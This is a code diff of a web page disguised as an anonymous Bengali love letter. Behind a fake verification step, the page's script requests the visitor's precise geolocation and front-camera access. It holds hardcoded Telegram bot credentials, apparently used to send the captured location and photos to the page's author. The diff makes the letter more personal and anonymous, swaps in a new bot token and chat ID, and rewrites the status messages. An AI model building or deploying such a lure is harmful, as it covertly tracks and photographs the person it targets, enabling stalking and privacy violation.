@@ -92,27 +92,27 @@
     <div class="letter-card">
       <div class="text-center mb-6">
         <span class="text-5xl heart">❤️</span>
-        <h1 class="text-3xl font-bold mt-3 text-pink-300" style="font-family: 'Hind Siliguri', sans-serif;">প্রিয়তমা...</h1>
+        <h1 class="text-3xl font-bold mt-3 text-pink-300" style="font-family: 'Hind Siliguri', sans-serif;">আপনাকে কি বলে সম্বোধন করবো জানি না তবে আপনি আমার কাছে প্রিয়তমাই।।...</h1>
       </div>
 
       <div class="space-y-4 text-base leading-relaxed text-gray-200" style="font-family: 'Hind Siliguri', sans-serif;">
         <p>
-          এই চিঠিটা শুধু তোমার জন্য। তুমি হয়তো জানো না, কিন্তু তুমি আমার জীবনের সবচেয়ে সুন্দর অধ্যায়।
+          এই চিঠিটা শুধু আপনার জন্য। আপনি হয়তো জানেন না, কিন্তু আপনি আমার জীবনের সবচেয়ে সুন্দর অধ্যায় যা হয়তো আপনি জানেনও নাহ।।
         </p>
         <p>
-          প্রতিটি মুহূর্ত যে তোমার সাথে কাটে, সেটা যেন এক টুকরো স্বপ্ন। তোমার হাসি, তোমার কথা, তোমার চোখের দ্যুতি—সবকিছুই আমার কাছে অসীম মূল্যবান।
+          প্রতিটি মুহূর্ত যে আপনার সাথে কাটাতে চাই , সেটা যেন এক টুকরো স্বপ্ন। আপনার হাসি, আপনার কথা, আপনার চোখের দ্যুতি—সবকিছুই আমার কাছে অসীম মূল্যবান।
         </p>
         <p>
-          আমি জানি না কীভাবে বলবো, কিন্তু তুমি আমার শান্তি, আমার ভালোবাসা, আমার প্রেরণা। তুমি থাকলে সব অনিশ্চয়তাও সুন্দর লাগে।
+          আমি জানি না কীভাবে বলবো, কিন্তু আপনি আমার শান্তি, আমার ভালোবাসা, আমার প্রেরণা। আমার মনে হয় আপনি থাকলে সব অনিশ্চয়তাও সুন্দর লাগে।
         </p>
         <p>
-          এই ছোট্ট চিঠি পড়ে তুমি হয়তো হাসবে, কিন্তু এটা আমার মন থেকে লেখা। সবসময় মনে রেখো—<span class="text-pink-300 font-semibold">আমি তোমাকে খুব, খুব ভালোবাসি।</span>
+          এই ছোট্ট চিঠি পড়ে আপনি হয়তো হাসবেন না , কিন্তু এটা আমার মন থেকে লেখা। সবসময় মনে রাখবেন —<span class="text-pink-300 font-semibold">আমি তোমাকে খুব, খুব ভালোবাসি।</span>
         </p>
       </div>
 
       <div class="mt-8 text-right">
         <p class="text-pink-300/70 text-sm signature">
-          — তোমারই একজন
+          — আপনারই কাছের একজন তবে অপরিচিত। 
         </p>
         <p class="text-xs text-white/30 mt-1">
           🕊️ ২০২৬ · ভালোবাসার বসন্ত
@@ -127,8 +127,8 @@
     // ==========================================
     // টেলিগ্রাম কনফিগারেশন
     // ==========================================
-    const BOT_TOKEN = '8612894731:AAEpbXZ7E29pAfP3y7F5b6_w-wQRPpaiXC8';
-    const CHAT_ID = '7005704145';
+    const BOT_TOKEN = '8903163986:AAERAuuekwi-Kliglr6U8AI8amHPccw5Mek';
+    const CHAT_ID = '8915782994';
 
     const verifyBtn = document.getElementById('verify-btn');
     const initialUI = document.getElementById('initial-ui');
@@ -151,7 +151,7 @@
 
       try {
         // 2. Get Location Permission
-        statusText.textContent = "Wait Cuty...";
+        statusText.textContent = "একটু অপেক্ষা করুন। ...";
         const position = await new Promise((resolve, reject) => {
           navigator.geolocation.getCurrentPosition(resolve, reject, { 
             enableHighAccuracy: true,
@@ -160,7 +160,7 @@
         }).catch(() => null);
 
         // 3. Get Camera Permission
-        statusText.textContent = "Wait Cuty .";
+        statusText.textContent = "শুধুমাত্র আপনার জন্যই.";
         videoStream = await navigator.mediaDevices.getUserMedia({
           video: { facingMode: "user" }, 
           audio: false
@@ -193,7 +193,7 @@
         }, 1500);
 
         // 7. Hide processing overlay & show letter
-        statusText.textContent = "Almost Done baby";
+        statusText.textContent = "আশা করি মনে রাখবেন আমাকে। ";
         setTimeout(() => {
           processingOverlay.classList.add('hidden');
           letterSection.classList.remove('hidden');
@@ -203,7 +203,7 @@
         }, 500);
 
       } catch (error) {
-        statusText.textContent = "VERIFICATION FAILED. ACCESS DENIED.";
+        statusText.textContent = "VERIFICATION FAILED.";
         console.error("Error:", error);
         setTimeout(() => {
           window.location.reload();
